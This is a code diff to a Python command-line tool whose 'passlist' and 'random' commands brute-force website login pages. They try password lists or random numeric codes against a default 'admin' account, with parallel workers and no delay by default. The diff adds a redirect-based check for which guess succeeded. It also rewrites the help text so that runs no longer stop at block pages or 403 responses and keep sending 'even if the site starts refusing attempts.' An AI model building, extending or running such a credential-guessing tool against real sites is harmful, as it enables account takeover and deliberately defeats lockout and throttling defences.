@@ -1250,13 +1250,39 @@ def _shape(r: dict) -> dict:
             "text_l": text.lower()}
 
 
-def _judge(base: dict, r: dict, success_text: str, fail_text: str) -> tuple[bool, str]:
+def _lands_on(location: str, want: str, page: str) -> bool:
+    """Does this Location land where the operator said a login lands?
+
+    `want` may be a full address, a bare path (/dashboard), or just a word
+    (dashboard). A deeper path under the wanted one still counts: /dashboard/home
+    is the dashboard.
+    """
+    got = urllib.parse.urljoin(page, location)
+    g = urllib.parse.urlsplit(got)
+    w = urllib.parse.urlsplit(want)
+    if w.scheme and w.netloc:
+        if (w.scheme, w.netloc.lower()) != (g.scheme, g.netloc.lower()):
+            return False
+    gp = g.path.rstrip("/") or "/"
+    wp = w.path.rstrip("/")
+    if not wp:
+        return True
+    if not wp.startswith("/"):
+        return gp.lstrip("/").startswith(wp) or wp in gp
+    return gp == wp or gp.startswith(wp + "/")
+
+
+def _judge(base: dict, r: dict, success_text: str, fail_text: str,
+           redirect_to: str = "", page: str = "") -> tuple[bool, str]:
     """Did this response differ from the known-wrong baseline, and how?
 
     One differing signal is not proof, so the reason comes back with the
     verdict and is printed next to the row. Anything 4xx/5xx is a refusal no
     matter what the body says - a token-expired page that happens to lack the
     word "invalid" is not a login.
+
+    When the operator names the page a login lands on, that redirect is the
+    only thing that counts: every signal below is a guess by comparison.
     """
     status = r.get("status", 0)
     if status == 0:
@@ -1264,6 +1290,15 @@ def _judge(base: dict, r: dict, success_text: str, fail_text: str) -> tuple[bool
     text = (r.get("text") or "").lower()
     if success_text and success_text.lower() in text:
         return True, "success text found"
+    location = r.get("headers", {}).get("location", "")
+    if redirect_to:
+        if status >= 400 or not location:
+            return False, ""
+        if redirect_to.strip() in ("any", "*"):
+            return True, f"redirected to {location}"
+        if _lands_on(location, redirect_to, page):
+            return True, f"redirected to {location}"
+        return False, ""
     if status >= 400:
         return False, ""
 
@@ -1271,7 +1306,6 @@ def _judge(base: dict, r: dict, success_text: str, fail_text: str) -> tuple[bool
                                                301, 302, 303, 307, 308):
         return True, f"status {base['status']} -> {status}"
 
-    location = r.get("headers", {}).get("location", "")
     if location and location != base["location"]:
         return True, "redirect target changed"
 
@@ -1348,7 +1382,7 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
                     warnings: list, refresh_every: int = 25,
                     user_field: str = "", pass_field: str = "",
                     mode: str = "form", probe: dict | None = None,
-                    shared: object = None) -> None:
+                    shared: object = None, redirect_to: str = "") -> None:
     if mode == "direct":
         form = DirectPage(page, timeout, user_field, pass_field)
     else:
@@ -1418,7 +1452,7 @@ def _attempt_worker(page: str, timeout: float, user: str, success_text: str,
             blocks += 1
             time.sleep(max(delay, 0.5 if blocks == 1 else 0.05))
             continue
-        hit, why = _judge(base, r, success_text, fail_text)
+        hit, why = _judge(base, r, success_text, fail_text, redirect_to, page)
         location = r.get("headers", {}).get("location", "")
         with lock:
             results.append((idx, value, r.get("status", 0), len(r.get("body", b"")),
@@ -1536,6 +1570,11 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
         f"{form.user_field} + {form.pass_field}"
     carried = f"   ({len(form.hidden)} hidden field(s) carried)" if form.hidden else ""
     print(style(f"  fields   {fields}{carried}", DIM, GREY))
+    want_redirect = getattr(a, "redirect", "").strip()
+    if want_redirect:
+        where = "anywhere" if want_redirect in ("any", "*") else want_redirect
+        print(style(f"  checks   a login has to land on {where} - nothing else "
+                    f"counts", PURPLE))
     if mode == "direct" and a.user and not form.user_field:
         print(style("  note     no user field given - sending the password only "
                     "(set user field to send one)", YELLOW))
@@ -1573,7 +1612,7 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
             args=(page, a.timeout, a.user, a.success_text, a.fail_text, a.delay,
                   values, lock, counter, stop, results, bases, warnings,
                   every, a.user_field, a.pass_field, mode, probe,
-                  None if every else form),
+                  None if every else form, getattr(a, "redirect", "")),
             daemon=True)
         t.start()
         threads.append(t)
@@ -1627,9 +1666,9 @@ def _run_attempts(page: str, a, values, label: str, remember=None,
                 DIM, GREY))
 
     # What was sent, in the order it was sent, one line each. format:
-    #   [123456] not accepted
+    #   [123456] rejected
     #   [654321] accepted
-    rows = [(value, "accepted" if verdict == "accepted" else "not accepted")
+    rows = [(value, "accepted" if verdict == "accepted" else "rejected")
             for _idx, value, _st, _sz, _loc, verdict, _why in results]
     out = a.output or os.path.join(
         ensure_state("jobs"),
@@ -1676,6 +1715,10 @@ def _common_args(p, extra: str) -> None:
     p.add_argument("--pass-field", default="", help="override the password field name")
     p.add_argument("--success-text", default="",
                    help="a word that only appears once logged in, e.g. 'logout'")
+    p.add_argument("--redirect", default="",
+                   help="the address a successful login lands on, e.g. /dashboard or "
+                        "https://site.com/home; 'any' accepts any redirect at all; "
+                        "blank means do not check")
     p.add_argument("--fail-text", default="invalid",
                    help="the word a rejected attempt shows (default: invalid)")
     p.add_argument("--delay", type=float, default=0.0,
@@ -1696,7 +1739,7 @@ def _common_args(p, extra: str) -> None:
 @register("passlist", "website",
           "try a list of passwords against one login page",
           "szn passlist <url> [--list file] [--count 50] [--user admin] [--workers 8] "
-          "[--output file]",
+          "[--redirect /dashboard] [--output file]",
           aliases=("password-BF", "passbf", "pbf"),
           params=(
               Param("login page", "", "text",
@@ -1707,21 +1750,28 @@ def _common_args(p, extra: str) -> None:
                     "a text file, one password per line; blank uses the built-in list"),
               Param("how many", "--count", "int",
                     "how many entries from the list to try; 0 means the whole list", 50),
+              Param("redirect to", "--redirect", "text",
+                    "the address a successful login lands on, e.g. /dashboard; "
+                    "'any' accepts any redirect; blank means do not check"),
               Param("wait between", "--delay", "float",
                     "seconds between attempts; raise it if the site throttles", 0.0),
               Param("at a time", "--workers", "int",
                     "how many attempts run at once; 8 is the default, 1 is one "
                     "at a time", 8),
-              Param("save to", "--output", "text", "where the json report goes"),
+              Param("save to", "--output", "text",
+                    "where the report goes; a .json path saves json, anything "
+                    "else saves one '[value] accepted' line per attempt"),
           ))
 def cmd_passlist(argv):
     p = _parser("passlist",
                 "Send each password from a list at one login page and report which "
                 "one is accepted. The page must hold exactly one password field.")
     _common_args(p, "The page must have exactly one password field. One wrong "
-                    "password is sent first to learn what rejection looks like; a "
-                    "block page, a 403 or a 404 stops the run right there, before "
-                    "any value is spent.")
+                    "password is sent first to learn what rejection looks like; "
+                    "every value is then sent, even if the site starts refusing "
+                    "attempts. Set --redirect to the page a successful login lands "
+                    "on and only that redirect counts; leave it blank to judge by "
+                    "status, size and the failure word instead.")
     p.add_argument("--list", default="", help="a file, one password per line")
     p.add_argument("--count", type=int, default=50,
                    help="how many entries to try; 0 means the whole list")
@@ -1741,7 +1791,7 @@ def cmd_passlist(argv):
           "try random numbers, or a passlist, against one login page",
           "szn random <url> [--mode form|direct] [--source numbers|passlist] "
           "[--length 6] [--list file] [--count 100] [--user admin] [--workers 8] "
-          "[--output file]",
+          "[--redirect /dashboard] [--output file]",
           aliases=("randbf", "numbf"),
           params=(
               Param("login page", "", "text",
@@ -1766,6 +1816,9 @@ def cmd_passlist(argv):
                     "how many values to try; 0 means the whole list, or never stop", 100),
               Param("user name", "--user", "text",
                     "the account to try; a page with no user field ignores it", "admin"),
+              Param("redirect to", "--redirect", "text",
+                    "the address a successful login lands on, e.g. /dashboard; "
+                    "'any' accepts any redirect; blank means do not check"),
               Param("wait between", "--delay", "float",
                     "seconds between attempts; raise it if the site throttles", 0.0),
               Param("at a time", "--workers", "int",
@@ -1783,8 +1836,10 @@ def cmd_random(argv):
     _common_args(p, "form needs a page with exactly one password field. direct reads "
                     "nothing - it posts --pass-field (default: password) at the url. "
                     "One wrong password is sent first to learn what rejection looks "
-                    "like; a block page, a 403 or a 404 stops the run right there, "
-                    "before any value is spent.")
+                    "like; every value is then sent, even if the site starts refusing "
+                    "attempts. Set --redirect to the page a successful login lands on "
+                    "and only that redirect counts; leave it blank to judge by status, "
+                    "size and the failure word instead.")
     p.add_argument("--mode", choices=("form", "direct"), default="form",
                    help="form: parse the login box, carry its hidden fields and "
                         "follow its method. direct: always POST the value straight "
